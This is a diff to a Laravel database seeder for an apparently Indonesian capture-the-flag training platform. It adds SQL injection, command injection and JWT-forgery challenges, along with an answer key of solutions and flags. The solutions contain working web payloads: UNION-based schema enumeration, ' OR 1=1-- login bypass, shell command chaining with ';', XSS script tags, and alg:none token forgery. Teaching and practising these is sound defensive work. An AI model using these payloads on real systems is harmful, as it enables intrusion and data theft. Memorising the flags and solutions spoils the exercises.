@@ -124,10 +124,62 @@ class DatabaseSeeder extends Seeder
                 'mode_target' => 'both',
                 'is_active'   => true,
             ],
+            [
+                'title'       => 'SQL Injection - Eksfiltrasi Katalog UNION',
+                'slug'        => 'sqli-union-catalog',
+                'category'    => 'web',
+                'difficulty'  => 'medium',
+                'points'      => 200,
+                'flag'        => 'FLAG{uni0n_s3l3ct_h3r0}',
+                'description' => 'Fitur pencarian katalog produk menggabungkan input pengguna secara langsung ke dalam query SQL SELECT. Eksploitasi celah ini menggunakan UNION-Based SQL Injection untuk menemukan tabel tersembunyi dan membaca flag di dalamnya.',
+                'hint'        => "1. Cari jumlah kolom dengan ORDER BY 1--, ORDER BY 2--, dst.\n2. Uji kolom mana yang tampil dengan UNION SELECT 1,2,3,4,5--\n3. Enumerasi tabel melalui information_schema.tables WHERE table_schema=database()--\n4. Enumerasi kolom tabel target melalui information_schema.columns, lalu dump datanya.",
+                'remediation' => "Gunakan query terparameterisasi atau Query Builder/Eloquent binding pada seluruh parameter pencarian, serta batasi hak akses database akun aplikasi.",
+                'mode_target' => 'both',
+                'is_active'   => true,
+            ],
+            [
+                'title'       => 'OS Command Injection - Diagnostik Jaringan',
+                'slug'        => 'command-injection-ping',
+                'category'    => 'web',
+                'difficulty'  => 'medium',
+                'points'      => 200,
+                'flag'        => 'FLAG{cmd_1nj3ct10n_sh3ll}',
+                'description' => 'Utilitas diagnostik ping meneruskan parameter host langsung ke interpreter shell sistem operasi tanpa penyaringan karakter khusus. Sisipkan perintah tambahan untuk menemukan dan membaca file flag.',
+                'hint'        => "Gunakan pemisah perintah shell seperti ';' atau '&&' setelah IP (contoh: 127.0.0.1; ls), lalu baca file yang ditemukan dengan perintah cat.",
+                'remediation' => "Hindari memanggil shell sistem secara langsung. Jika harus menjalankan perintah OS, gunakan API aman tanpa shell (execFile/escapeshellarg) dan terapkan validasi whitelist IP/hostname yang ketat.",
+                'mode_target' => 'both',
+                'is_active'   => true,
+            ],
+            [
+                'title'       => 'Broken Access Control - Manipulasi Token JWT',
+                'slug'        => 'jwt-role-tampering',
+                'category'    => 'web',
+                'difficulty'  => 'medium',
+                'points'      => 250,
+                'flag'        => 'FLAG{jwt_t0k3n_f0rg3ry}',
+                'description' => 'Portal Mitra API memakai JSON Web Token (JWT) untuk memverifikasi peran pengguna. Celah validasi algoritma dan secret yang lemah memungkinkan penyerang memalsukan klaim role menjadi admin.',
+                'hint'        => "Dekode token JWT (Base64URL). Anda dapat mengganti header 'alg' menjadi 'none' dan mengubah payload 'role' menjadi 'admin', atau memecahkan secret HS256 yang lemah ('secret123').",
+                'remediation' => "Tolak token dengan algoritma 'none' secara eksplisit, gunakan secret acak berentropi tinggi atau kunci asimetris RS256/EdDSA, dan selalu verifikasi signature di sisi server.",
+                'mode_target' => 'both',
+                'is_active'   => true,
+            ],
+        ];
+
+        $solutions = [
+            'sqli-login-bypass' => "1. Buka halaman toko /lab/sqli-login.\n2. Pada kolom Username, masukkan payload bypass otentikasi seperti: ' OR 1=1-- atau admin' -- (kosongkan password).\n3. Query di backend menjadi SELECT * FROM users WHERE username = '' OR 1=1-- ' AND password = '' LIMIT 1, sehingga kondisi WHERE selalu bernilai TRUE.\n4. Panel pengelola toko terbuka dan menampilkan flag: FLAG{sql1_byp4ss_m4st3r}.",
+            'idor-profile-leak' => "1. Buka endpoint /lab/idor?id=1.\n2. Amati parameter query ?id=1 pada URL yang mengembalikan profil pengguna berdasarkan ID tanpa pengecekan sesi.\n3. Ubah nilai id menjadi 99 (/lab/idor?id=99) untuk mengakses profil hidden_admin.\n4. Salin flag dari profil tersebut: FLAG{id0r_p4th_tr4v3rs4l}.",
+            'xss-reflected' => "1. Buka endpoint /lab/xss.\n2. Masukkan payload JavaScript ke kolom pencarian, misalnya: <script>alert(1)</script> atau <img src=x onerror=alert(1)>.\n3. Input direfleksikan tanpa HTML encoding ke dalam DOM sehingga skrip dieksekusi oleh browser.\n4. Flag muncul setelah payload terdeteksi: FLAG{xss_r3fl3ct3d_pwn3d}.",
+            'info-disclosure-recon' => "1. Akses file kebijakan crawler di /robots.txt.\n2. Temukan entri Disallow yang mengarah ke rute tersembunyi /itec/secret-debug-panel.\n3. Buka URL /itec/secret-debug-panel di browser.\n4. Ambil flag yang tercantum di konsol debug: FLAG{h1dd3n_p4n3l_f0und}.",
+            'crypto-caesar-cipher' => "1. Amati ciphertext: SYNT{p43f4e_p1cu3e_pe4px3q}.\n2. Perhatikan pola prefix CTF 'SYNT' yang memiliki 4 huruf seperti 'FLAG'.\n3. Hitung pergeseran alfabet dengan rotasi 13 (ROT13) untuk mendapatkan: FLAG{c43s4r_c1ph3r_cr4ck3d}.",
+            'wave-a-flag' => "1. Unduh binary tantangan bernama warm dari halaman detail tantangan.\n2. Berikan izin eksekusi: chmod +x warm\n3. Jalankan dengan argumen bantuan: ./warm -h\n4. Program akan mencetak flag: FLAG{b1scu1ts_4nd_gr4vy_57d8c79}.",
+            'sqli-union-catalog' => "1. Buka /lab/sqli-search.\n2. Tentukan jumlah kolom: ' ORDER BY 5-- (sukses) dan ' ORDER BY 6-- (error), berarti ada 5 kolom.\n3. Cek refleksi kolom: ' UNION SELECT 1,2,3,4,5-- \n4. Enumerasi daftar tabel di database aktif:\n' UNION SELECT 1, table_name, 3, 4, 5 FROM information_schema.tables WHERE table_schema=database()-- \n5. Setelah menemukan tabel secrets, enumerasi kolomnya:\n' UNION SELECT 1, column_name, 3, 4, 5 FROM information_schema.columns WHERE table_name='secrets'-- \n6. Dump isi tabel secrets:\n' UNION SELECT 1, `key`, 3, 4, `value` FROM secrets-- \n7. Flag ditemukan: FLAG{uni0n_s3l3ct_h3r0}.",
+            'command-injection-ping' => "1. Buka utilitas diagnostik /lab/cmd-ping.\n2. Masukkan host diikuti pemisah perintah shell, misalnya: 127.0.0.1; ls\n3. Output menampilkan file flag.txt di direktori kerja.\n4. Baca isi file dengan payload: 127.0.0.1; cat flag.txt untuk mendapatkan FLAG{cmd_1nj3ct10n_sh3ll}.",
+            'jwt-role-tampering' => "1. Buka /lab/jwt-portal dan salin token JWT tamu yang diberikan.\n2. Ubah header menjadi {\"alg\":\"none\",\"typ\":\"JWT\"} dan payload menjadi {\"sub\":\"1042\",\"username\":\"mitra_tamu\",\"role\":\"admin\"}, lalu encode Base64URL.\n3. Kirim token baru (header.payload.) untuk membuka akses admin dan mendapatkan FLAG{jwt_t0k3n_f0rg3ry}.",
         ];
 
         $challengeModels = [];
         foreach ($challengesData as $data) {
+            $data['solution'] = $solutions[$data['slug']] ?? ($data['solution'] ?? null);
             $challengeModels[$data['slug']] = Challenge::updateOrCreate(
                 ['slug' => $data['slug']],
                 $data
